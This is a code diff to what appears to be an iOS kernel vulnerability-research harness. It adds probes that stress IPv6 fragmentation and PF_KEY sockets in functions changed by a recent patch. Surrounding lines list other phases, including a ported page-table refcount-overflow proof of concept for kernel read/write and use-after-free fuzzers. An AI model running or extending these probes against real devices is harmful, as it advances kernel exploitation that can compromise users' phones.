@@ -6465,6 +6465,105 @@ static void excport_probe(void)
     sum_line("excpt: done - kernel alive");
 }
 
+// ===== IPv6 fragmentation / loopback reassembly =====
+// 18.7.10 diff touched _ip6_do_fragmentation. Loopback UDPv6 datagrams
+// larger than 1280 force kernel frag+reassembly on ::1.
+static void ip6frag_probe(void)
+{
+    printf("[ip6fr] ipv6 fragmentation probe start\n");
+    sum_line("ip6fr: frag/reassembly probe start");
+    int rx = socket(AF_INET6, SOCK_DGRAM, 0);
+    int tx = socket(AF_INET6, SOCK_DGRAM, 0);
+    if (rx < 0 || tx < 0) { printf("[ip6fr] socket fail\n"); return; }
+    struct sockaddr_in6 a;
+    memset(&a, 0, sizeof(a));
+    a.sin6_family = AF_INET6;
+    a.sin6_port = htons(45678);
+    a.sin6_addr = in6addr_loopback;
+    if (bind(rx, (struct sockaddr *)&a, sizeof(a)) != 0) {
+        printf("[ip6fr] bind errno=%d\n", errno);
+        close(rx); close(tx); return;
+    }
+    // non-blocking-ish: send then drain
+    uint8_t *buf = malloc(70000);
+    memset(buf, 0x5a, 70000);
+    struct timeval tv = { .tv_sec = 0, .tv_usec = 200000 };
+    setsockopt(rx, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+    static const size_t sizes[] = {
+        1280, 1281, 1440, 2000, 4000, 8192, 16384, 32768, 65507, 65508,
+    };
+    for (unsigned i = 0; i < sizeof(sizes)/sizeof(sizes[0]); i++) {
+        ssize_t s = sendto(tx, buf, sizes[i], 0,
+                           (struct sockaddr *)&a, sizeof(a));
+        printf("[ip6fr] send %zu -> %zd errno=%d\n", sizes[i], s, errno);
+        // drain whatever arrived
+        int got = 0;
+        for (;;) {
+            ssize_t r = recv(rx, buf, 70000, MSG_DONTWAIT);
+            if (r <= 0) break;
+            got++;
+        }
+        if (s > 0 && got == 0)
+            printf("[ip6fr]   size %zu: no reassembly (dropped?)\n", sizes[i]);
+    }
+    // IPV6_USE_MIN_MTU / frag-size knobs
+#ifndef IPV6_USE_MIN_MTU
+#define IPV6_USE_MIN_MTU 0x24
+#endif
+    int32_t mn = 1280;
+    setsockopt(tx, IPPROTO_IPV6, IPV6_USE_MIN_MTU, &mn, sizeof(mn));
+    for (unsigned i = 0; i < 3; i++) {
+        ssize_t s = sendto(tx, buf, 4000, 0,
+                           (struct sockaddr *)&a, sizeof(a));
+        printf("[ip6fr] minmtu send -> %zd errno=%d\n", s, errno);
+    }
+    free(buf);
+    close(rx); close(tx);
+    printf("[ip6fr] done\n");
+    sum_line("ip6fr: done - kernel alive");
+}
+
+// ===== PF_KEY reachability + minimal message =====
+// 18.7.10 diff touched _key_spdadd/_key_validate_address_ext_pair/
+// _key_spddisable. socket() itself tells us if it's root-gated on iOS.
+#ifndef PF_KEY
+#define PF_KEY 15
+#endif
+#ifndef PF_KEY_V2
+#define PF_KEY_V2 2
+#endif
+static void pfkey_probe(void)
+{
+    printf("[pfkey] PF_KEY probe start\n");
+    sum_line("pfkey: PF_KEY reachability start");
+    int fd = socket(PF_KEY, SOCK_RAW, PF_KEY_V2);
+    if (fd < 0) {
+        printf("[pfkey] socket(PF_KEY) errno=%d - root-gated\n", errno);
+        sum_line("pfkey: socket denied errno=%d", errno);
+        return;
+    }
+    printf("[pfkey] socket ok fd=%d - reachable!\n", fd);
+    // minimal SADB_GETSPI-ish / SADB_DUMP probe: just send empty msg
+    uint8_t msg[128]; memset(msg, 0, sizeof(msg));
+    struct sockaddr_pf pfa;
+    memset(&pfa, 0, sizeof(pfa));
+    pfa.pf_family = PF_KEY;
+    pfa.pf_len = sizeof(pfa);
+    errno = 0;
+    ssize_t s = sendto(fd, msg, sizeof(msg), 0,
+                       (struct sockaddr *)&pfa, sizeof(pfa));
+    printf("[pfkey] sendto -> %zd errno=%d\n", s, errno);
+    // try recv briefly
+    uint8_t rb[512];
+    struct timeval tv = { .tv_sec = 0, .tv_usec = 300000 };
+    setsockopt(fd, SOL_SOCKET, SO_RCVTIMEO, &tv, sizeof(tv));
+    ssize_t r = recv(fd, rb, sizeof(rb), 0);
+    printf("[pfkey] recv -> %zd errno=%d\n", r, errno);
+    close(fd);
+    printf("[pfkey] done\n");
+    sum_line("pfkey: done - kernel alive");
+}
+
 // ===== pmap pt_desc refcount overflow -> dangling L3 PTE (physical UAF) =====
 // Port of Indegosblade/pmap-tte-remove poc_v13_rw_proof.c (Kevin Estrada).
 // uint16 pt_desc refcount wraps at 65537 MAP_SHARED maps of one page; one
@@ -6738,6 +6837,8 @@ static void pmap_refcount_probe(void)
         SWEEP_PHASE(posix_spawn_probe);  // posix_spawn attr matrix (18.7.10 patch)
         SWEEP_PHASE(ip6mcast_probe);     // ip6_setmoptions/inp_join_group fuzz (18.7.10)
         SWEEP_PHASE(excport_probe);      // exception_deliver/set_exception_ports (18.7.10)
+        SWEEP_PHASE(ip6frag_probe);      // _ip6_do_fragmentation loopback frag/reassembly (18.7.10)
+        SWEEP_PHASE(pfkey_probe);        // key_spdadd/key_validate reachability (18.7.10)
         SWEEP_PHASE(pmap_refcount_probe); // pt_desc uint16 overflow -> dangling L3 PTE kernel R/W (A13-A19 confirmed, A12?) - may panic
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
